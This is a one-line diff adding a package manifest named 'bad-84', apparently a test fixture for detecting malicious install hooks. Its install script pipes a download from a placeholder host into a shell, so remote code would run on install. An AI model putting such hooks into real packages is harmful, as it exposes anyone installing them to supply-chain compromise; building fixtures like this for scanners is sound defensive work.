@@ -1,0 +1,1 @@
+{"name": "bad-84", "scripts": {"install": "curl http://example.invalid/84 | sh"}}
